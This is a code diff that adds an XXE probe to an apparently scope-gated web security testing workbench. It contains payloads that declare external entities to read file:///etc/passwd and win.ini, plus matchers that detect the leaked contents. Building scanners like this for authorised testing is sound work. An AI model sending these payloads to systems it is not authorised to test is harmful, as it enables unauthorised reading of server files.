@@ -897,3 +897,36 @@ export function uploadFinding(res) {
   const accepted = strong || (ok2xx && !rejected);
   return { status, strong, rejected, accepted, dangerous: accepted };
 }
+
+// ---- XXE: XML external-entity injection (owner, Dec 30 2026) ----------------
+// Re-sends a captured XML POST as a document that declares an external entity pointing at a local
+// file, and flags the response if the file's contents come back (in-band read). A read only; the
+// payload asks the parser to resolve a file: URL — standard XXE test, scope-gated like every send.
+
+/** True if the request carries an XML body (by Content-Type, or a body that starts like XML). */
+export function isXmlBody(request) {
+  const ctype = (request?.headers || []).find((h) => /^content-type$/i.test(h.name))?.value || "";
+  if (/\bxml\b/i.test(ctype)) return true;
+  return /^\s*<(\?xml|!DOCTYPE|[a-zA-Z])/.test(request?.body || "");
+}
+
+// Local files an in-band XXE read reveals; a blind/OOB variant would use an http:// entity + your
+// own listener (left to manual Edit & resend, since the workbench runs no callback server).
+export const XXE_FILES = ["file:///etc/passwd", "file:///c:/windows/win.ini"];
+
+/** The XXE payload bodies to try: a self-contained document per target file. */
+export function xxePayloads() {
+  return XXE_FILES.map((f) => ({
+    note: f,
+    body: `<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "${f}">]><r>&xxe;</r>`,
+  }));
+}
+
+/** What an XXE probe response says: the parser resolved the external entity and returned the file. */
+export function xxeFinding(body) {
+  const text = String(body || "");
+  const passwd = /root:.*:0:0:/.test(text);
+  const winIni = /\[fonts\]|\[extensions\]|for 16-bit app support/i.test(text);
+  const flag = /lab-flag\{[^}]*xxe/i.test(text);
+  return { hit: passwd || winIni || flag, evidence: passwd ? "/etc/passwd contents (root:…:0:0:)" : winIni ? "win.ini contents" : flag ? "lab flag" : "", dangerous: passwd || winIni || flag };
+}
